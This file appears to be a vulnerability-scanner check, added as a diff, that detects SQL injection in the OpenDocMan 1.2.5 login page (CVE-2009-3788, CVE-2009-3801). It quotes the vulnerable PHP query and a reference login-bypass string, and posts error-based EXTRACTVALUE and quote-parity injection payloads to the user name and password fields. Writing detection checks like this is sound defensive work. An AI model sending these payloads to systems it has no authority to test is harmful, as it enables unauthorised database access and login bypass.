@@ -1,0 +1,359 @@
+# OpenDocMan 1.2.5 index.php login SQL injection
+# (CVE-2009-3788: frmuser / Username, CVE-2009-3801: frmpass / Password).
+#
+# Vulnerable code (OpenDocMan 1.2.5 / 1.2.5.1, index.php, upstream git tag 1.2.5.1):
+#   $frmuser = $_POST['frmuser']; $frmpass = $_POST['frmpass'];
+#   $query = "SELECT id, username, password FROM user WHERE username = '$frmuser'
+#             AND password = password('$frmpass')";
+#   $result = mysql_query("$query") or die ("Error in query: $query. " . mysql_error());
+# (valid_username() only requires frmuser to start with a letter or digit, and the
+# dataDir must be writable for the query to run.) 1.2.5.2 passes $_GET / $_POST /
+# $_REQUEST through sanitize() (cleanInput() + mysql_real_escape_string()) in
+# config.php; later releases keep an equivalent sanitizer.
+#
+# Detection, per candidate directory ("", /opendocman, /OpenDocMan, /odm, /docman):
+#   1. GET <dir>/index.php must show the OpenDocMan login form (frmuser field and the
+#      "OpenDocMan" text of the page / footer).
+#   2. Error-based computed proof, one request per field, no login performed:
+#        frmuser = noctis<r>' AND EXTRACTVALUE(1,CONCAT(0x7e,<a>*<b>))-- -
+#        frmpass = <r>') AND EXTRACTVALUE(1,CONCAT(0x7e,<c>*<d>))-- -
+#      die() prints the MySQL error, which carries "XPATH syntax error: '~<product>'"
+#      — the product is computed by the database and never sent. QoD 97.
+#   3. Fallback when that proof does not come back for a field (MySQL 5.0 has no
+#      EXTRACTVALUE): quote-parity pair — a single trailing quote must print the
+#      application's "Error in query: SELECT ..." page with a MySQL syntax error, the
+#      same value with a doubled quote (a valid SQL literal) must not. QoD 75.
+#   4. Footer "OpenDocMan v<version>" below 1.2.5.2 with no injection confirmed:
+#      version-only finding, QoD 70 (magic_quotes_gpc on, errors hidden, dataDir not
+#      writable...).
+#
+# Better than the reference check (OpenVAS/Greenbone NVT
+# 2009/gb_opendocman_xss_n_sql_inj_vuln.nasl, OID 1.3.6.1.4.1.25623.1.0.900885,
+# GPL-2.0-only), which POSTs frmuser=admin' OR '1'='1&frmpass= and reports a
+# "Location: out.php" redirect:
+#   - no login: the reference check opens a session as "admin", and only when an
+#     account named admin exists and the query returns exactly one row
+#     (mysql_num_rows() == 1); the computed error proof needs no account at all;
+#   - both CVEs are tested, each on its own field (the reference check only tests
+#     frmuser), with per-finding cves;
+#   - a random computed marker instead of a login redirect, and a quote-parity
+#     control for the fallback;
+#   - the candidate install directories are probed directly.
+#
+# CVSS: NVD v2 7.5 for both CVEs (no v3 score).
+uid: d2bc20c7-7d91-4ede-beb0-f3837a274d30
+name: "OpenDocMan index.php login SQL injection"
+description: >-
+  Looks for the OpenDocMan login page (index.php with the frmuser field) in the web
+  root and in /opendocman, /OpenDocMan, /odm and /docman, then tests the user name
+  and the password fields of the login form separately. For each field it posts a
+  login whose value closes the SQL string and adds EXTRACTVALUE() over the product of
+  two random numbers: when the page prints the database error carrying that computed
+  product, the field is evaluated inside the login SQL query. When this proof does
+  not come back, a value ending with one quote must print the application's
+  "Error in query" page with a MySQL syntax error while the same value with a
+  doubled quote must not. The user name and the password field are reported as
+  separate findings. When neither field is confirmed, an OpenDocMan version below
+  1.2.5.2 shown in the page footer is reported with lower confidence. No login is
+  performed and no data is read or changed.
+category: sqli
+cves: [CVE-2009-3788, CVE-2009-3801]
+cvss: 7.5
+severity: high
+confidence_base: 0.30
+tags: [opendocman, document-management, php, mysql, sqli, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2009-3788"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2009-3801"
+  - "https://github.com/opendocman/opendocman/compare/1.2.5.1...1.2.5.2"
+  - "http://www.securityfocus.com/bid/36777"
+  # OpenVAS/Greenbone NASL 2009/gb_opendocman_xss_n_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  # Random operands and value prefix shared by every directory.
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      let c = rand_int(100000, 999999);
+      let d = rand_int(100000, 999999);
+      #{ a: a, b: b, c: c, d: d, ab: "" + (a * b), cd: "" + (c * d), r: rand_str(8) }
+    store_as: rv
+
+  # Loop group: every following step runs once per directory. Pre-initialise the
+  # stored results so a failed request never leaves them undefined or holding the
+  # previous directory's reply.
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/opendocman", "/OpenDocMan", "/odm", "/docman"]
+
+  - id: init-uxv
+    action: set_var
+    var_name: uxv
+    var_value: {status: 0, body: ""}
+
+  - id: init-pxv
+    action: set_var
+    var_name: pxv
+    var_value: {status: 0, body: ""}
+
+  - id: init-uq
+    action: set_var
+    var_name: uq
+    var_value: {status: 0, body: ""}
+
+  - id: init-uqc
+    action: set_var
+    var_name: uqc
+    var_value: {status: 0, body: ""}
+
+  - id: init-pq
+    action: set_var
+    var_name: pq
+    var_value: {status: 0, body: ""}
+
+  - id: init-pqc
+    action: set_var
+    var_name: pqc
+    var_value: {status: 0, body: ""}
+
+  - id: login-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: page
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(page.body) == "string" { page.body } else { "" };
+      let ok = page.status == 200 && ereg("name=[\"']?frmuser[\"' >]", b, true)
+        && ereg("OpenDocMan", b);
+      let vm = eregmatch("OpenDocMan v([0-9]+(\\.[0-9]+)+)", b);
+      let ver = if ok && vm.len() > 1 { vm[1] } else { "" };
+      // Releases below 1.2.5.2: 0.x, 1.0.x, 1.1.x, 1.2, 1.2.0-1.2.4.x, 1.2.5, 1.2.5.0, 1.2.5.1.
+      let old = ereg("^(0(\\.[0-9]+)*|1\\.[01](\\.[0-9]+)*|1\\.2(\\.[0-4](\\.[0-9]+)*)?|1\\.2\\.5(\\.[01])?)$", ver);
+      #{ ok: ok, ver: ver, old: old }
+    store_as: fp
+
+  # ── error-based computed proof, user name field (CVE-2009-3788) ──
+  - id: user-extractvalue
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "fp.ok"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Referer: "{{scheme}}://{{target_host}}:{{port}}{{dir}}/index.php"
+    body: "frmuser=noctis{{rv.r}}%27+AND+EXTRACTVALUE%281%2CCONCAT%280x7e%2C{{rv.a}}%2A{{rv.b}}%29%29--+-&frmpass={{rv.r}}&login=Enter"
+    store_as: uxv
+
+  # ── error-based computed proof, password field (CVE-2009-3801) ──
+  - id: pass-extractvalue
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "fp.ok"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Referer: "{{scheme}}://{{target_host}}:{{port}}{{dir}}/index.php"
+    body: "frmuser=noctis{{rv.r}}&frmpass={{rv.r}}%27%29+AND+EXTRACTVALUE%281%2CCONCAT%280x7e%2C{{rv.c}}%2A{{rv.d}}%29%29--+-&login=Enter"
+    store_as: pxv
+
+  - id: xv-verdict
+    action: script
+    code: |
+      fn xpath(r, prod) {
+        type_of(r) == "map" && type_of(r.body) == "string"
+          && ereg("XPATH syntax error: (?:'|&#0?39;|&#x27;|&apos;)?~" + prod + "([^0-9]|$)", r.body)
+      }
+      #{ u: fp.ok && xpath(uxv, rv.ab), p: fp.ok && xpath(pxv, rv.cd) }
+    store_as: xv
+
+  # ── quote-parity fallback, only for a field without the computed proof ──
+  - id: user-quote
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "fp.ok && !xv.u"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Referer: "{{scheme}}://{{target_host}}:{{port}}{{dir}}/index.php"
+    body: "frmuser=noctis{{rv.r}}%27&frmpass={{rv.r}}&login=Enter"
+    store_as: uq
+
+  - id: user-quote-control
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "fp.ok && !xv.u"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Referer: "{{scheme}}://{{target_host}}:{{port}}{{dir}}/index.php"
+    body: "frmuser=noctis{{rv.r}}%27%27&frmpass={{rv.r}}&login=Enter"
+    store_as: uqc
+
+  - id: pass-quote
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "fp.ok && !xv.p"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Referer: "{{scheme}}://{{target_host}}:{{port}}{{dir}}/index.php"
+    body: "frmuser=noctis{{rv.r}}&frmpass={{rv.r}}%27&login=Enter"
+    store_as: pq
+
+  - id: pass-quote-control
+    action: http_request
+    method: POST
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "fp.ok && !xv.p"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Referer: "{{scheme}}://{{target_host}}:{{port}}{{dir}}/index.php"
+    body: "frmuser=noctis{{rv.r}}&frmpass={{rv.r}}%27%27&login=Enter"
+    store_as: pqc
+
+  - id: verdict
+    action: script
+    code: |
+      // The application's die() page: "Error in query: SELECT ... noctis<r> ...
+      // <MySQL syntax error>".
+      fn sql_err(r, tag) {
+        type_of(r) == "map" && type_of(r.body) == "string"
+          && ereg("Error in query: ?SELECT ", r.body)
+          && stridx(r.body, tag) >= 0
+          && ereg("error in your SQL syntax", r.body)
+      }
+      // Control answered normally: a reply, without the "Error in query" page.
+      fn clean(r) {
+        type_of(r) == "map" && r.status >= 200 && r.status < 400
+          && type_of(r.body) == "string" && !ereg("Error in query", r.body)
+      }
+      let tag = "noctis" + rv.r;
+      let u75 = fp.ok && !xv.u && sql_err(uq, tag) && clean(uqc);
+      let p75 = fp.ok && !xv.p && sql_err(pq, tag) && clean(pqc);
+      let any = xv.u || xv.p || u75 || p75;
+      #{ u97: xv.u, p97: xv.p, u75: u75, p75: p75, found: any,
+         v70: fp.ok && !any && fp.old, ver: fp.ver }
+    store_as: v
+
+  - id: user-confirmed
+    action: match
+    source: rv.ab
+    pattern: "."
+    condition: "v.u97"
+    on_match:
+      finding:
+        cves: [CVE-2009-3788]
+        title: "OpenDocMan index.php SQL injection (frmuser)"
+        description: "The OpenDocMan login (index.php) concatenates the frmuser (user name) field into its SQL query without escaping, and prints the database error. An unauthenticated attacker can run arbitrary SQL, read the user table with its password hashes, and bypass the login."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/index.php with frmuser=noctis{{rv.r}}' AND EXTRACTVALUE(1,CONCAT(0x7e,{{rv.a}}*{{rv.b}}))-- - printed the MySQL error XPATH syntax error: '~{{rv.ab}}' carrying the product computed by the database."
+        remediation: "Upgrade OpenDocMan to 1.2.5.2 or later (current releases use escaped parameters), and restrict access to the application until then."
+
+  - id: user-quote-confirmed
+    action: match
+    source: rv.ab
+    pattern: "."
+    condition: "v.u75"
+    on_match:
+      finding:
+        cves: [CVE-2009-3788]
+        title: "OpenDocMan index.php SQL injection (frmuser)"
+        description: "The OpenDocMan login (index.php) concatenates the frmuser (user name) field into its SQL query without escaping, and prints the database error. An unauthenticated attacker can run arbitrary SQL, read the user table with its password hashes, and bypass the login."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "POST {{dir}}/index.php with frmuser=noctis{{rv.r}}' printed the \"Error in query: SELECT ...\" page with a MySQL syntax error; the same user name with a doubled quote (noctis{{rv.r}}'') was answered without a query error."
+        remediation: "Upgrade OpenDocMan to 1.2.5.2 or later (current releases use escaped parameters), and restrict access to the application until then."
+
+  - id: pass-confirmed
+    action: match
+    source: rv.cd
+    pattern: "."
+    condition: "v.p97"
+    on_match:
+      finding:
+        cves: [CVE-2009-3801]
+        title: "OpenDocMan index.php SQL injection (frmpass)"
+        description: "The OpenDocMan login (index.php) concatenates the frmpass (password) field into its SQL query without escaping, and prints the database error. An unauthenticated attacker can run arbitrary SQL, read the user table with its password hashes, and bypass the login."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST {{dir}}/index.php with frmpass={{rv.r}}') AND EXTRACTVALUE(1,CONCAT(0x7e,{{rv.c}}*{{rv.d}}))-- - printed the MySQL error XPATH syntax error: '~{{rv.cd}}' carrying the product computed by the database."
+        remediation: "Upgrade OpenDocMan to 1.2.5.2 or later (current releases use escaped parameters), and restrict access to the application until then."
+
+  - id: pass-quote-confirmed
+    action: match
+    source: rv.cd
+    pattern: "."
+    condition: "v.p75"
+    on_match:
+      finding:
+        cves: [CVE-2009-3801]
+        title: "OpenDocMan index.php SQL injection (frmpass)"
+        description: "The OpenDocMan login (index.php) concatenates the frmpass (password) field into its SQL query without escaping, and prints the database error. An unauthenticated attacker can run arbitrary SQL, read the user table with its password hashes, and bypass the login."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "POST {{dir}}/index.php with frmpass={{rv.r}}' printed the \"Error in query: SELECT ...\" page with a MySQL syntax error; the same password with a doubled quote ({{rv.r}}'') was answered without a query error."
+        remediation: "Upgrade OpenDocMan to 1.2.5.2 or later (current releases use escaped parameters), and restrict access to the application until then."
+
+  - id: version-only
+    action: match
+    source: v.ver
+    pattern: "."
+    condition: "v.v70"
+    on_match:
+      finding:
+        title: "OpenDocMan index.php SQL injection (version {{v.ver}})"
+        description: "The OpenDocMan login page reports a version below 1.2.5.2, whose index.php puts the frmuser and frmpass fields into the login SQL query without escaping. The injection was not confirmed on this host (magic_quotes_gpc, hidden database errors or an unwritable data directory can block the test requests); the finding rests on the version only."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "{{dir}}/index.php shows the OpenDocMan login form with the footer \"OpenDocMan v{{v.ver}}\" (below 1.2.5.2); the injection requests were not confirmed."
+        remediation: "Upgrade OpenDocMan to 1.2.5.2 or later, and restrict access to the application until then."
+
+  # One install reported: stop the directory loop.
+  - id: done
+    action: match
+    source: rv.ab
+    pattern: "."
+    condition: "v.found || v.v70"
+    on_match:
+      stop: true
